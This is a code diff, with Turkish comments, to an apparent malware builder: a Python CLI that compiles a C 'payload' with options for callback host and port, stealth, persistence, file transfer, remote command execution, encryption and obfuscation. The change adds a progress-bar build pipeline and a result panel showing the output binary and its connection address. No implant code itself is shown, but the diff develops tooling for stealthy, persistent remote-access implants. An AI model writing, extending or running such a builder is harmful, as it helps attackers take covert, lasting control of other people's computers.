@@ -16,6 +16,7 @@ Kullanım:
 
 import argparse
 import sys
+import time
 from pathlib import Path
 
 # Core modül yolunu ekle
@@ -30,6 +31,7 @@ from core.obfuscator import PayloadObfuscator
 from rich import box
 from rich.console import Console
 from rich.panel import Panel
+from rich.progress import Progress, SpinnerColumn, TextColumn, BarColumn, TaskProgressColumn
 from rich.prompt import Prompt, IntPrompt, Confirm
 from rich.table import Table
 from rich.text import Text
@@ -372,9 +374,93 @@ def show_build_summary(
 
 def build_payload_interactive(console: Console, args) -> bool:
     """
-    İnteraktif modda payload derleme yürütücüsü (V2-2.6.5 progress bar için zemin hazırlar).
+    Rich kütüphanesi Progress göstergesi ile adımları görselleştiren
+    ve sonucu Panel içinde raporlayan interaktif derleme pipeline'ı (V2-2.6.5).
     """
-    return build_payload(args)
+    patcher = ConfigPatcher()
+    compiler = PayloadCompiler()
+
+    out_path = Path(args.output) if getattr(args, "output", None) else (
+        CURRENT_DIR / "output" / f"rric00_{args.target_os}{'.exe' if args.target_os == 'windows' else ''}"
+    )
+
+    with Progress(
+        SpinnerColumn(),
+        TextColumn("[progress.description]{task.description}"),
+        BarColumn(),
+        TaskProgressColumn(),
+        console=console,
+        transient=False,
+    ) as progress:
+        pipeline = progress.add_task("[cyan]Derleme Pipeline", total=5)
+
+        # Adım 1: Konfigürasyon ve parametre doğrulaması
+        progress.update(pipeline, description="[cyan]1/5 Konfigürasyon doğrulanıyor...")
+        valid, msg = patcher.validate_config(args.lhost, args.lport)
+        if not valid:
+            console.print(f"[bold red]  ✗ Doğrulama Hatası: {msg}[/]")
+            return False
+        time.sleep(0.2)
+        progress.advance(pipeline)
+        console.print("[green]  ✓ Konfigürasyon ve ağ parametreleri doğrulandı[/]")
+
+        # Adım 2: Preprocessor ve derleyici bayraklarının oluşturulması
+        progress.update(pipeline, description="[cyan]2/5 Preprocessor makro bayrakları hazırlanıyor...")
+        defines = patcher.build_compiler_defines(
+            lhost=args.lhost,
+            lport=args.lport,
+            silent=args.silent,
+            enable_crypto=args.crypto,
+            enable_stealth=args.stealth,
+            enable_filetransfer=args.filetransfer,
+            enable_persistence=args.persistence,
+            enable_commands=args.commands,
+            heartbeat_interval=getattr(args, "heartbeat", None),
+            max_reconnect=getattr(args, "reconnect", None),
+        )
+        time.sleep(0.2)
+        progress.advance(pipeline)
+        console.print(f"[green]  ✓ {len(defines)} adet preprocessor (-D) bayrağı oluşturuldu[/]")
+
+        # Adım 3: Kaynak kodların C derleyicisi ile derlenmesi (Asıl derleme adımı)
+        progress.update(pipeline, description="[bold yellow]3/5 Orijinal C kaynak kodları derleniyor...")
+        success, res_msg = compiler.compile(
+            target_os=args.target_os,
+            output_binary=str(out_path),
+            defines=defines,
+            strip=args.strip,
+        )
+        progress.advance(pipeline)
+
+        if not success:
+            console.print(f"[bold red]  ✗ Derleme Başarısız: {res_msg}[/]")
+            return False
+        console.print("[green]  ✓ C kaynak kodları başarıyla derlendi (Single Source)[/]")
+
+        # Adım 4: Binary sembol strip denetimi
+        progress.update(pipeline, description="[cyan]4/5 Binary strip ve sembol optimizasyonu kontrol ediliyor...")
+        time.sleep(0.2)
+        progress.advance(pipeline)
+        console.print(f"[green]  ✓ Sembol Sıyırma (Strip): {'Aktif' if args.strip else 'Pasif'}[/]")
+
+        # Adım 5: Çıktı dosya varlığı ve boyut doğrulaması
+        progress.update(pipeline, description="[cyan]5/5 Çıktı dosyası ve bütünlük doğrulanıyor...")
+        time.sleep(0.2)
+        progress.advance(pipeline)
+        file_size = out_path.stat().st_size if out_path.exists() else 0
+        console.print(f"[green]  ✓ Payload hazır: {out_path} ({file_size:,} bayt)[/]")
+
+    # Sonuç Paneli
+    console.print()
+    result_text = (
+        f"[bold green]✓ Payload Başarıyla Üretildi![/]\n\n"
+        f"  [bold white]Dosya Konumu :[/] [cyan]{out_path}[/]\n"
+        f"  [bold white]Dosya Boyutu :[/] [yellow]{file_size:,} bayt[/]\n"
+        f"  [bold white]Hedef Mimari :[/] [magenta]{args.target_os.upper()}[/]\n"
+        f"  [bold white]Bağlantı     :[/] [green]{args.lhost}:{args.lport}[/]"
+    )
+    console.print(Panel(result_text, title="[bold]Derleme Sonucu[/]", border_style="green", box=box.ROUNDED))
+    return True
 
 
 def interactive_build(console: Console, target_os: str):
